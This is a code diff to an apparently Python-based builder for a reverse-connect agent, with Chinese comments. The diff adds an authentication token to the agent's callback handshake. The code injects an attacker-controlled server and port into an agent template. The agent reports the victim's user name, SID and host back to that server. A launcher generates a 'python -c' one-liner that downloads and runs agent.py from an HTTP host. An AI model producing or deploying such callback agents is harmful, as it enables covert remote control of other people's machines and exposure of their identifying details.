@@ -21,6 +21,7 @@ SRV_TOKEN = "__OE_SRV__"
 PORT_TOKEN = "__OE_PORT__"
 VER_TOKEN = "__OE_VER__"
 RECONNECT_TOKEN = "__OE_RECONNECT__"
+TOKEN_TOKEN = "__OE_TOKEN__"
 
 PY_INTERPS = ("auto", "python", "py -3", "python3")
 
@@ -38,6 +39,7 @@ import time
 
 SRV = __OE_SRV__
 PORT = __OE_PORT__
+TOK = __OE_TOKEN__
 VER = "__OE_VER__"
 RECONNECT = __OE_RECONNECT__
 
@@ -527,7 +529,11 @@ def main():
         reader = sock.makefile("rb")
         # HELLO 必须走 base64：中文用户名/机器名用 ASCII 编码会抛 UnicodeEncodeError，
         # 被兜底吞掉后表现为「投放成功但等不到反连」
-        _send(sock, "HELLO3 " + _b64("%s|%s|%s|%s" % (VER, user, sid, host)))
+        if TOK:
+            _send(sock, "HELLO4 " + _b64("%s|%s|%s|%s|%s"
+                                        % (VER, user, sid, host, TOK)))
+        else:
+            _send(sock, "HELLO3 " + _b64("%s|%s|%s|%s" % (VER, user, sid, host)))
         bye = False
         try:
             bye = _serve(sock, reader, user, sid, host)
@@ -557,12 +563,14 @@ except Exception:
 '''
 
 
-def build_py_script(srv, port, reconnect=RECONNECT_S, version=PROTO_VERSION):
+def build_py_script(srv, port, reconnect=RECONNECT_S, version=PROTO_VERSION,
+                    token=""):
     """把回连地址/端口/版本/重连间隔注入 Python 版脚本，返回字节。"""
     text = (AGENT_PY.replace(SRV_TOKEN, repr(str(srv)))
             .replace(PORT_TOKEN, str(int(port)))
             .replace(VER_TOKEN, str(version))
-            .replace(RECONNECT_TOKEN, str(int(reconnect))))
+            .replace(RECONNECT_TOKEN, str(int(reconnect)))
+            .replace(TOKEN_TOKEN, repr(str(token or ""))))
     return text.encode("utf-8")
 
 
@@ -614,4 +622,3 @@ def build_py_launcher(http_host, http_port, path="/agent.py"):
     """便于排查的等价命令行（与 cmd3 一致，不带 shell 兜底）。"""
     return '%s -c "%s"' % ("python", _py_code("http://%s:%d%s"
                                              % (http_host, int(http_port), path)))
-
